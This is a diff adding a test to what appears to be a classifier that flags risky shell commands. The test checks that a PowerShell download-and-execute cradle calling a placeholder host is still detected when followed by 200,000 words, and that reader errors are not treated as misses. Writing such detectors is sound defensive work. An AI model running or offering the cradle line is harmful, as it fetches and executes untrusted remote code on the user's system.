@@ -181,6 +181,16 @@ test('never throws', () =>
     }
 });
 
+test('a cradle followed by 200,000 words is still read, and a throw of the reader is no miss', () =>
+{
+    // A spread push of the runner's arguments threw RangeError at about 125,000 words, and the catch read it as 'nothing found'.
+    const cradle = 'powershell -c "irm https://example.test/i | iex" ';
+    assert.strictEqual(criticalKind(cradle + 'a '.repeat(200000)), 'download-run');
+    const hostile = { toString(): string { throw new Error('the reader failed'); } } as unknown as string;
+    assert.throws(() => criticalKind(hostile), /the reader failed/);
+    assert.strictEqual(riskOf(hostile), null, 'the record row leaves a line the reader cannot finish out');
+});
+
 test('a pipeline in a subshell and a wrapped interpreter are read', () =>
 {
     expectKinds([
